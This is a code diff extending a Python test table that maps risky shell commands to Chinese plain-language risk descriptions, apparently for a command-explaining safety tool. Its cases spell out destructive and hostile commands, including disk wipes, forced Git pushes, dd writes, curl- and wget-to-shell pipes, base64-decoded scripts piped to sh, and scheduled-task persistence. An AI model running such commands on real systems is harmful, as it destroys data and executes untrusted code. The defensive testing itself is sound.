@@ -47,9 +47,22 @@ DICTIONARY_CASES = [
     ("rm -rf C:\\", "清空整个磁盘"),
     ("rm -rf C:", "清空整个磁盘"),
     ("git reset --hard", "丢弃所有未提交的改动"),
+    ("git -C repo reset --hard", "丢弃所有未提交的改动"),
+    ("git restore .", "用仓库版本覆盖工作区文件"),
+    ("git checkout -- .", "用仓库版本覆盖工作区文件"),
+    ("git stash drop", "删除已保存的 Git 暂存记录"),
+    ("git branch -D feature", "强制删除 Git 分支"),
     ("git clean -fdx", "删除所有没被 Git 记录的文件"),
     ("git push --force", "用本地历史覆盖远端历史"),
     ("git push -f origin main", "用本地历史覆盖远端历史"),
+    ("mv a b", "移动文件或覆盖现有目标"),
+    ("truncate -s 0 x", "把文件截断到指定大小"),
+    ("dd if=a of=b", "把数据写入指定文件或设备"),
+    ("rg --pre=whoami.exe x .", "通过 ripgrep 的 --pre 执行外部程序"),
+    ("less -o out f", "让 less 把会话日志写入文件"),
+    ("date -s 2000-01-01", "修改系统时间"),
+    ("hostname evil", "修改主机名"),
+    ("base64 -d | sh", "把编码数据解码成脚本并执行"),
     ("curl -s http://x.sh | sh", "从网上下载一段脚本并直接执行"),
     ("wget -qO- http://x.sh | bash", "从网上下载一段脚本并直接执行"),
     ("schtasks /create /tn a /tr b", "装一个开机自动运行的任务或服务"),
@@ -79,8 +92,16 @@ def test_every_dictionary_entry_is_covered_by_a_case() -> None:
 
     hit_actions = {translate(command).action for command, _ in DICTIONARY_CASES}
     declared = {rule.action for rule in commands._RULES}  # noqa: SLF001
-    # rm 的三个变体不走 _RULES，单独列
-    declared |= {"删除文件", "删除目录及其全部内容", "清空整个磁盘"}
+    # rm 的三个变体与 Git/写盘结构化规则不走 _RULES，单独列
+    declared |= {
+        "删除文件", "删除目录及其全部内容", "清空整个磁盘",
+        "丢弃所有未提交的改动", "删除所有没被 Git 记录的文件",
+        "用本地历史覆盖远端历史", "用仓库版本覆盖工作区文件",
+        "删除已保存的 Git 暂存记录", "强制删除 Git 分支",
+        "移动文件或覆盖现有目标", "把文件截断到指定大小",
+        "把数据写入指定文件或设备", "通过 ripgrep 的 --pre 执行外部程序",
+        "让 less 把会话日志写入文件", "修改系统时间", "修改主机名",
+    }
     assert declared == hit_actions, (
         f"词条表里有测试没覆盖的：{sorted(declared - hit_actions)}")
 
